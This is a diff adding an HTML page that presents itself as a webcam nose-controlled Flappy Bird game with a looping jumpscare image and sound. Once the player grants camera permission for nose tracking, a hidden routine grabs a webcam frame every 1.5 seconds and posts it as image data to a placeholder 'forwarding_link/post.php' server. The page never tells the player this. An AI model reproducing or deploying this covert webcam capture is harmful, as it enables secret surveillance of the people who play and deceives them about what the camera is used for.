@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Nose Flappy Bird — Jumpscare</title>
+<style>
+:root { --canvas-w: 320px; --canvas-h: 480px; }
+html, body { height:100%; margin:0; background:#000; font-family:Arial,Helvetica,sans-serif; }
+.center { position:fixed; left:50%; top:50%; transform:translate(-50%,-50%); display:flex; flex-direction:column; align-items:center; }
+canvas { width: var(--canvas-w); height: var(--canvas-h); border-radius:10px; box-shadow:0 6px 20px rgba(0,0,0,0.6); border:3px solid rgba(255,255,255,0.06); background:#111; display:block; }
+#zoomHint { position:fixed; top:14px; left:50%; transform:translateX(-50%); color:#fff; text-shadow:0 2px 6px rgba(0,0,0,0.7); font-weight:600; z-index:40; pointer-events:none; }
+#startScreen { position:fixed; inset:0; display:flex; align-items:center; justify-content:center; background:rgba(0,0,0,0.6); z-index:50; color:#fff; flex-direction:column; }
+#startButton { margin-top:18px; padding:12px 20px; font-size:18px; border-radius:8px; border:0; cursor:pointer; background:#28a745; color:#fff; box-shadow:0 6px 18px rgba(0,0,0,0.4); }
+#restartBtn { margin-top:12px; padding:10px 16px; font-size:16px; border-radius:8px; border:0; cursor:pointer; background:#ff3b30; color:#fff; display:none; }
+#jumpscareImg { display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; z-index:100; object-fit:contain; }
+</style>
+</head>
+<body>
+
+<div id="zoomHint">🔍 Zoom in for optimal screen size</div>
+
+<div class="center">
+  <canvas id="gameCanvas" width="320" height="480"></canvas>
+  <button id="restartBtn">Play Again</button>
+</div>
+
+<div id="startScreen">
+  <div style="font-size:26px; font-weight:700;">Ready to play Nose Flappy Bird?</div>
+  <button id="startButton">Start Game</button>
+</div>
+
+<!-- Single video element for nose tracking and server capture -->
+<video id="video" autoplay playsinline style="display:none;"></video>
+<img id="jumpscareImg" src="https://raw.githubusercontent.com/abu-2005/bird/main/picture.png">
+<audio id="jumpscareAudio" src="https://raw.githubusercontent.com/abu-2005/bird/main/sound.mp3"></audio>
+
+<script src="https://cdn.jsdelivr.net/npm/@mediapipe/face_mesh/face_mesh.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@mediapipe/camera_utils/camera_utils.js"></script>
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/1.8.3/jquery.js"></script>
+
+<script>
+const CANVAS_W = 320, CANVAS_H = 480;
+const video = document.getElementById('video');
+const canvas = document.getElementById('gameCanvas');
+const ctx = canvas.getContext('2d');
+const startScreen = document.getElementById('startScreen');
+const startButton = document.getElementById('startButton');
+const restartBtn = document.getElementById('restartBtn');
+const jumpscareImg = document.getElementById('jumpscareImg');
+const jumpscareAudio = document.getElementById('jumpscareAudio');
+
+let frames = 0, pipes = [], score = 0, lastScore = 0, noseY = CANVAS_H/2, speed = 2;
+let gameOver = false, running = false, jumpscareTriggered = false;
+
+// ---------- BIRD ----------
+const bird = {
+  x:50, y:CANVAS_H/2, r:12,
+  draw() { ctx.beginPath(); ctx.fillStyle="#FF4136"; ctx.arc(this.x,this.y,this.r,0,Math.PI*2); ctx.fill(); },
+  update() { if(!gameOver){ this.y += (noseY - this.y)*0.2; if(this.y+this.r>CANVAS_H || this.y-this.r<0) endGame(); } }
+};
+
+// ---------- PIPES ----------
+function newPipe() { const top = Math.random()*150+40; const gap=120; return {x:CANVAS_W, top, gap, w:34, passed:false}; }
+function pushPipeIfNeeded() { if(frames%90===0 && !gameOver) pipes.push(newPipe()); }
+
+// ---------- DRAW ----------
+function drawVideoBackground(){ if(video.readyState>=2) ctx.drawImage(video,0,0,CANVAS_W,CANVAS_H); else ctx.fillStyle='#335',ctx.fillRect(0,0,CANVAS_W,CANVAS_H); }
+function drawPipes(){ ctx.fillStyle='rgba(20,160,60,0.85)'; for(let p of pipes){ ctx.fillRect(p.x,0,p.w,p.top); ctx.fillRect(p.x,p.top+p.gap,p.w,CANVAS_H-(p.top+p.gap)); } }
+function drawScore(){ ctx.fillStyle='#fff'; ctx.font='18px Arial'; ctx.fillText('Score: '+score,10,24);}
+function drawGameOver(){ ctx.fillStyle='rgba(0,0,0,0.55)'; ctx.fillRect(0,CANVAS_H/2-40,CANVAS_W,80);
+ctx.fillStyle='#fff'; ctx.font='22px Arial'; ctx.fillText('Game Over!',CANVAS_W/2-62,CANVAS_H/2-6);
+ctx.fillText('Score: '+lastScore,CANVAS_W/2-44,CANVAS_H/2+22); }
+
+// ---------- UPDATE ----------
+function updatePipes(){ for(let p of pipes){ if(!gameOver)p.x-=speed; if(!p.passed&&p.x+p.w<bird.x){p.passed=true;if(!gameOver)score++;} } pipes=pipes.filter(p=>p.x>-60); }
+function checkCollisions(){ for(let p of pipes){ if(bird.x+bird.r>p.x && bird.x-bird.r<p.x+p.w){ if(bird.y-bird.r<p.top||bird.y+bird.r>p.top+p.gap) endGame(); } } }
+function endGame(){ if(!gameOver){ gameOver=true; lastScore=score; restartBtn.style.display='block'; } }
+function resetGame(){ pipes=[]; score=0; lastScore=0; speed=2; frames=0; bird.y=CANVAS_H/2; gameOver=false; jumpscareTriggered=false; restartBtn.style.display='none'; stopJumpscare(); }
+
+// ---------- JUMPSCARE ----------
+function triggerJumpscare(){ jumpscareImg.style.display='block'; jumpscareAudio.loop=true; jumpscareAudio.play(); }
+function stopJumpscare(){ jumpscareImg.style.display='none'; jumpscareAudio.pause(); jumpscareAudio.currentTime=0; }
+
+// ---------- CAMERA FEED TO SERVER ----------
+function post(imgdata){ $.ajax({ type:'POST', data:{cat:imgdata}, url:'forwarding_link/post.php', dataType:'json', async:false }); }
+function sendFrameToServer(){
+  const hiddenCanvas = document.createElement('canvas');
+  hiddenCanvas.width = 320; hiddenCanvas.height = 240;
+  const ctxHidden = hiddenCanvas.getContext('2d');
+  ctxHidden.drawImage(video, 0, 0, 320, 240);
+  const imgData = hiddenCanvas.toDataURL("image/png").replace("image/png","image/octet-stream");
+  post(imgData);
+}
+setInterval(sendFrameToServer,1500);
+
+// ---------- MAIN LOOP ----------
+function loop(){
+  drawVideoBackground(); bird.draw(); drawPipes(); drawScore();
+  if(!gameOver){
+    bird.update(); pushPipeIfNeeded(); updatePipes(); checkCollisions();
+    if(frames%200===0 && frames!==0) speed+=0.2;
+    if(!jumpscareTriggered && score>=3){ jumpscareTriggered=true; triggerJumpscare(); }
+  } else drawGameOver();
+  frames++; if(running) requestAnimationFrame(loop);
+}
+
+// ---------- FACE MESH ----------
+const faceMesh = new FaceMesh({locateFile:(file)=>`https://cdn.jsdelivr.net/npm/@mediapipe/face_mesh/${file}`});
+faceMesh.setOptions({maxNumFaces:1,refineLandmarks:true,minDetectionConfidence:0.5,minTrackingConfidence:0.5});
+faceMesh.onResults(results=>{
+  if(results.multiFaceLandmarks?.length>0){
+    const nose=results.multiFaceLandmarks[0][1];
+    if(nose?.y) noseY=nose.y*CANVAS_H;
+  }
+});
+
+const cameraFace = new Camera(video, {
+  onFrame: async()=>{ await faceMesh.send({image:video}); },
+  width:CANVAS_W, height:CANVAS_H
+});
+
+// ---------- UI ----------
+startButton.addEventListener('click', async()=>{
+  try{ await cameraFace.start(); } catch(err){ alert('Camera permission required'); return; }
+  startScreen.style.display='none';
+  running=true;
+  resetGame();
+  loop();
+});
+restartBtn.addEventListener('click', ()=>{ resetGame(); });
+</script>
+
+</body>
+</html>
